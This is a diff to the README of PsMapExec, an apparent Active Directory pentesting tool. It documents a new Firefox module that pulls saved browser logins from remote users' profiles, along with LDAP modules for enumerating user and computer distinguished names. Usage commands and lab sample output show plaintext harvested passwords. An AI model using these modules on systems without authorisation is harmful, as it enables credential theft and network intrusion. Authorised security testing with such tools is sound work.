@@ -22,6 +22,7 @@ Many of the modules in PsMapExec will produce a fair bit of output. By default m
   <li><a href="#ekeys">ekeys</a></li>
   <li><a href="#files">Files</a></li>
   <li><a href="#filezilla">Filezilla</a></li>
+  <li><a href="#firefox">Firefox</a></li>
   <li><a href="#kerbdump">Kerbdump</a></li>
   <li><a href="#logonpasswords">LogonPasswords</a></li>
   <li><a href="#lsa">LSA</a></li>
@@ -75,11 +76,13 @@ Many of the modules in PsMapExec will produce a fair bit of output. By default m
   <li><a href="#information-gathering">Information Gathering</a>
     <ul>
       <li><a href="#admincount">AdminCount</a></li>
+      <li><a href="#computerdns">ComputerDNs</a></li>
       <li><a href="#computersids">ComputerSIDs</a></li>
       <li><a href="#maq">MAQ</a></li>
       <li><a href="#userdescriptions">UserDescriptions</a></li>
       <li><a href="#userlogonrestrictions">UserLogonRestrictions</a></li>
       <li><a href="#userpasswords">UserPasswords</a></li>
+      <li><a href="#userdns">UserDNs</a></li>
       <li><a href="#usersids">UserSIDs</a></li>
     </ul>
   </li>
@@ -105,6 +108,7 @@ Many of the modules in PsMapExec will produce a fair bit of output. By default m
 <ul>
   <li><a href="#dpapi">DPAPI</a></li>
   <li><a href="#ekeys">ekeys</a></li>
+  <li><a href="#firefox">Firefox</a></li>
   <li><a href="#kerbdump">Kerbdump</a></li>
   <li><a href="#logonpasswords">LogonPasswords</a></li>
   <li><a href="#lsa">LSA</a></li>
@@ -578,12 +582,51 @@ WinRM   10.10.10.111    DC02.security.local           Windows Server 2019 Standa
 
 &nbsp;
 
+<a name="firefox"></a>
+## > Firefox
+
+### Description
+
+Enumerates each users directory for Firefox profiles that are not protected by a primary password.
+
+For each system output is stored in `$pwd\PME\Tickets\Firefox\`
+
+### Optional Parameters
+
+| Parameter     | Value | Description                        |
+|--------------|-------|------------------------------------|
+| -ShowOutput  | N/A   | Displays each target output to the console |
+| -SuccessOnly | N/A   | Display only successful results    |
+
+### Usage
+```powershell
+# Standard execution
+PsMapExec [Method] -Targets [Targets] -Module Firefox -ShowOutput
+```
+> Example Output
+```
+PS > PsMapExec WMI -Targets Workstations -Domain essos.local -Module firefox -ShowOutput
+
+WMI   192.168.56.199  GOAD-WS08   ESSOS.LOCAL   Windows 10 Pro       [+] SUCCESS
+
+User       URL                   Username               Password
+----       ---                   --------               --------
+khal.drogo https://tryhackme.com khal.drogo@essos.local horse
+moe        https://tryhackme.com moe@essos.local        Password123
+moe        https://tryhackme.com moe_2@essos.local      Password12345
+```
+
+
+&nbsp;
+
+&nbsp;
+
 <a name="kerbdump"></a>
 ## > KerbDump
 
 Dumps Kerberos tickets on the remote system. The code is based on PowerShell Kerberos by Michael Zhmaylo (MzHmO): [https://github.com/MzHmO/PowershellKerberos](https://github.com/MzHmO/PowershellKerberos)
 
-For each system output is stored in $pwd\PME\Tickets\KerbDump\\
+For each system output is stored in `$pwd\PME\Tickets\KerbDump\`
 
 ### Optional Parameters
 
@@ -2169,9 +2212,31 @@ Enterprise Admins
 Enterprise Key Admins
 ```
 
+### ComputerDNs
+
+Obtains each computer object dinstinguishedName in the domain.
+
+```powershell
+PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module ComputerDNs
+```
+> Example Output
+```
+PS > PsMapExec LDAP -Targets meereen -domain essos.local -Module ComputerSIDs
+
+LDAP   192.168.56.12   MEEREEN     ESSOS.LOCAL   Windows Server 2016 Standard Evaluation   [+] SUCCESS
+
+[*] Computer distinguisedNames
+
+sAMAccountName distnguishedName
+-------------- ----------------
+BRAAVOS$       CN=BRAAVOS,OU=Laps,DC=essos,DC=local
+GOAD-WS08$     CN=GOAD-WS08,CN=Computers,DC=essos,DC=local
+MEEREEN$       CN=MEEREEN,OU=Domain Controllers,DC=essos,DC=local
+```
+
 ### ComputerSIDs
 
-Obtains each computer SID in the domain
+Obtains each computer object SID in the domain
 
 ```powershell
 PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module ComputerSIDs
@@ -2210,7 +2275,7 @@ Machine Account Quota: 10
 
 ### UserDescriptions
 
-Obtains each user that has a description.
+Obtains each user object that has a description.
 
 ```powershell
 PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module UserDescriptions
@@ -2274,6 +2339,32 @@ LDAP   192.168.56.10   KINGSLANDING   SEVENKINGDOMS.LOCAL         Windows Server
 sAMAccountName userPassword unixPassword
 -------------- ------------ ------------
 admin_1        Password123     Un1xPass!
+```
+### UserDNs
+
+Obtains each user object dinstinguishedName in the domain.
+
+```powershell
+PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module UserDNs
+```
+> Example Output
+```
+PS > PsMapExec LDAP -Targets meereen -domain essos.local -Module UserDNs
+
+LDAP   192.168.56.12   MEEREEN     ESSOS.LOCAL   Windows Server 2016 Standard Evaluation   [+] SUCCESS
+
+[*] User distinguisedNames
+
+sAMAccountName     distnguishedName
+--------------     ----------------
+Administrator      CN=Administrator,CN=Users,DC=essos,DC=local
+daenerys.targaryen CN=daenerys.targaryen,CN=Users,DC=essos,DC=local
+DefaultAccount     CN=DefaultAccount,CN=Users,DC=essos,DC=local
+drogon             CN=drogon,CN=Users,DC=essos,DC=local
+Guest              CN=Guest,CN=Users,DC=essos,DC=local
+jorah.mormont      CN=jorah.mormont,CN=Users,DC=essos,DC=local
+khal.drogo         CN=khal.drogo,CN=Users,DC=essos,DC=local
+krbtgt             CN=krbtgt,CN=Users,DC=essos,DC=local
 ```
 
 ### UserSIDs
